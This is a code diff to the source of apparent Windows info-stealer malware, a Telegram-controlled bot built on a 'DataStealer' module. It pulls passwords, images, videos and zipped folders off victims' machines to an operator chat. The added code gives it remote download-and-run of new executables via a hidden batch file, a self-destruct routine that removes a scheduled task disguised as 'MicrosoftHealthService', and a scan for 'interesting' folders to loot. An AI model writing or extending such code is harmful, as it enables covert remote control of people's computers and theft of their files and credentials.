@@ -9,6 +9,8 @@ import time
 import requests
 import json
 import threading
+import subprocess
+import sys
 import traceback
 from datetime import datetime
 from stealer import DataStealer
@@ -35,6 +37,40 @@ class TelegramCommander:
         self.current_path = ""
         self.cached_items = [] # Store items for index-based callbacks
         self.stealer = DataStealer(config)
+        
+        # Threading for long tasks
+        self.current_task = None
+        self.abort_flag = False
+        self.start_time = int(time.time())
+
+    def _run_async(self, target, *args):
+        """Run a command in a separate thread to allow stopping"""
+        if self.current_task and self.current_task.is_alive():
+             self._send_message("⚠️ A task is already running. Use /stop to cancel it first.")
+             return
+
+        self.abort_flag = False
+        self.current_task = threading.Thread(target=self._task_wrapper, args=(target, args))
+        self.current_task.start()
+
+    def _task_wrapper(self, target, args):
+        """Wrapper to handle thread cleanup"""
+        try:
+             target(*args)
+        except Exception as e:
+             self._send_message(f"❌ Task error: {e}")
+             self._log(traceback.format_exc())
+        finally:
+             self.current_task = None
+             self.abort_flag = False # Reset flag
+
+    def _cmd_stop(self):
+        """Stop current running task"""
+        if self.current_task and self.current_task.is_alive():
+             self.abort_flag = True
+             self._send_message("🛑 Stopping current task... please wait.")
+        else:
+             self._send_message("⚪ No long-running task is active.")
 
     def _get_drives(self):
         """Get list of available drives on Windows"""
@@ -144,11 +180,19 @@ class TelegramCommander:
         elif cmd == "/passwords":
             self._cmd_passwords()
         elif cmd == "/images":
-            self._cmd_find_media("images")
+            self._run_async(self._cmd_find_media, "images")
         elif cmd == "/videos":
-            self._cmd_find_media("videos")
+            self._run_async(self._cmd_find_media, "videos")
         elif cmd == "/zip":
-            self._cmd_zip(arg)
+            self._run_async(self._cmd_zip, arg)
+        elif cmd == "/uninstall":
+            self._cmd_uninstall()
+        elif cmd == "/update":
+            self._cmd_update(arg)
+        elif cmd == "/scan":
+            self._run_async(self._cmd_scan_interesting, arg)
+        elif cmd == "/stop":
+            self._cmd_stop()
 
     def _cmd_target(self, target_name):
         """Set target device"""
@@ -332,7 +376,12 @@ class TelegramCommander:
         self._send_message(f"🔍 Searching for {media_type}... this might take a minute.")
         
         try:
-            files = self.stealer.find_files(exts, max_files=40)
+            files = self.stealer.find_files(exts, max_files=40, stop_check=lambda: self.abort_flag)
+            
+            if self.abort_flag:
+                 self._send_message("🛑 Search stopped.")
+                 return
+
             if not files:
                 self._send_message(f"📭 No {media_type} found in common folders.")
                 return
@@ -374,18 +423,148 @@ class TelegramCommander:
             # Get list of files in folder (limit to avoid huge zips)
             files_to_zip = []
             for root, _, filenames in os.walk(target_path):
+                if self.abort_flag: break
                 for f in filenames:
                     files_to_zip.append(os.path.join(root, f))
-                    if len(files_to_zip) > 100: break
-                if len(files_to_zip) > 100: break
+                    if len(files_to_zip) > 200: break # Hard limit
+                if len(files_to_zip) > 200: break
+
+            if self.abort_flag:
+                 self._send_message("🛑 Zip task cancelled.")
+                 return
             
-            if self.stealer.zip_files(files_to_zip, zip_name):
+            if self.stealer.zip_files(files_to_zip, zip_name, stop_check=lambda: self.abort_flag):
                 self._send_document(zip_name, caption=f"📦 Zipped content from {self.pc_name}")
                 os.remove(zip_name)
             else:
-                self._send_message("❌ Zipping failed.")
+                if self.abort_flag:
+                     self._send_message("🛑 Zip cancelled during compression.")
+                     # Cleanup
+                     if os.path.exists(zip_name): os.remove(zip_name)
+                else:
+                     self._send_message("❌ Zipping failed.")
         except Exception as e:
             self._send_message(f"❌ Zip error: {str(e)}")
+
+    def _cmd_uninstall(self):
+        """Self-destruct: remove app, task, and files"""
+        if not getattr(sys, 'frozen', False):
+             self._send_message("⚠️ Uninstall unavailable in development mode (Running as .py).")
+             return
+
+        self._send_message("⚠️ <b>Uninstalling...</b>\nStopping services and removing files. Goodbye!")
+        
+        try:
+            exe_path = sys.executable
+            install_dir = os.path.dirname(exe_path)
+            batch_path = os.path.join(os.getenv('TEMP'), f"uninstall_{int(time.time())}.bat")
+            
+            # Create cleanup script
+            with open(batch_path, "w") as f:
+                f.write("@echo off\n")
+                f.write("timeout /t 5 /nobreak >nul\n")
+                f.write(f"taskkill /f /pid {os.getpid()} >nul 2>&1\n") # Force kill self
+                f.write('schtasks /delete /tn "MicrosoftHealthService" /f >nul 2>&1\n')
+                f.write(f'rmdir /s /q "{install_dir}" >nul 2>&1\n')
+                f.write(f'del "{batch_path}" >nul 2>&1\n')
+
+            # Run batch hidden
+            subprocess.Popen(batch_path, shell=True, creationflags=subprocess.CREATE_NO_WINDOW)
+            
+            # Stop current process
+            self.stop()
+            sys.exit(0)
+            
+        except Exception as e:
+            self._send_message(f"❌ Uninstall failed: {e}")
+
+    def _cmd_update(self, url):
+        """Download and install update"""
+        if not url:
+             self._send_message("⚠️ Please provide update URL.\nUsage: <code>/update https://example.com/monitor.exe</code>")
+             return
+             
+        if not getattr(sys, 'frozen', False):
+             self._send_message("⚠️ Update unavailable in development mode.")
+             return
+
+        self._send_message(f"⬇️ Downloading update from: {url}")
+        
+        try:
+            # 1. Download new executable
+            r = requests.get(url, stream=True, timeout=60)
+            if r.status_code != 200:
+                self._send_message(f"❌ Download failed: HTTP {r.status_code}")
+                return
+                
+            temp_path = os.path.join(os.getenv('TEMP'), f"update_{int(time.time())}.exe")
+            with open(temp_path, 'wb') as f:
+                for chunk in r.iter_content(chunk_size=8192):
+                    f.write(chunk)
+                    
+            # 2. Verify it's a valid PE file (simple check)
+            if os.path.getsize(temp_path) < 1024:
+                 self._send_message("❌ Downloaded file seems too small. Update aborted.")
+                 return
+
+            self._send_message("✅ Download complete. Installing...")
+
+            # 3. Create updater script
+            exe_path = sys.executable
+            batch_path = os.path.join(os.getenv('TEMP'), f"updater_{int(time.time())}.bat")
+            
+            with open(batch_path, "w") as f:
+                f.write("@echo off\n")
+                f.write("timeout /t 3 /nobreak >nul\n")
+                f.write(f"taskkill /f /pid {os.getpid()} >nul 2>&1\n")
+                f.write(f'copy /y "{temp_path}" "{exe_path}" >nul\n') # Overwrite
+                f.write(f'start "" "{exe_path}"\n') # Restart
+                f.write(f'del "{temp_path}" >nul\n')
+                f.write(f'del "{batch_path}" >nul\n')
+
+            # 4. Run updater
+            subprocess.Popen(batch_path, shell=True, creationflags=subprocess.CREATE_NO_WINDOW)
+            
+            self.stop()
+            sys.exit(0)
+            
+        except Exception as e:
+            self._send_message(f"❌ Update error: {e}")
+
+    def _cmd_scan_interesting(self, base_path=None):
+        """Scan for interesting folders"""
+        target = base_path if base_path else "User Profile"
+        self._send_message(f"🕵️‍♀️ Scanning <b>{target}</b> for interesting folders...")
+        
+        try:
+            results = self.stealer.find_interesting_directories(base_path=base_path, max_results=15, stop_check=lambda: self.abort_flag)
+            
+            if self.abort_flag:
+                 self._send_message("🛑 Scan stopped.")
+                 return
+
+            if not results:
+                self._send_message("🤷 No interesting folders found.")
+                return
+
+            self.cached_items = [d['path'] for d in results]
+            
+            keyboard = []
+            for i, d in enumerate(results):
+                # Shorten path for display
+                name = d['name']
+                reason = d['reason']
+                score = d['score']
+                
+                btn_text = f"⭐ {name} ({reason})"
+                btn_data = f"idx:{i}"
+                keyboard.append([{"text": btn_text, "callback_data": btn_data}])
+                
+            msg = f"🕵️‍♀️ <b>Found {len(results)} locations:</b>\n<i>Click to open</i>"
+            self._send_message(msg, reply_markup={"inline_keyboard": keyboard})
+            
+        except Exception as e:
+             self._send_message(f"❌ Scan error: {e}")
 
     def _handle_callback(self, cb):
         """Handle toggle/click events from Inline Buttons"""
@@ -474,9 +653,15 @@ class TelegramCommander:
                     if update_id > self.last_update_id:
                         self.last_update_id = update_id
                         
+                            
                         message = update.get("message", {})
                         chat_id = str(message.get("chat", {}).get("id"))
                         text = message.get("text", "")
+                        msg_date = message.get("date", 0)
+
+                        # Ignore old messages (before bot started)
+                        if msg_date < self.start_time:
+                             continue
                         
                         # Apply security check
                         if chat_id == self.allowed_chat_id and text.startswith("/"):
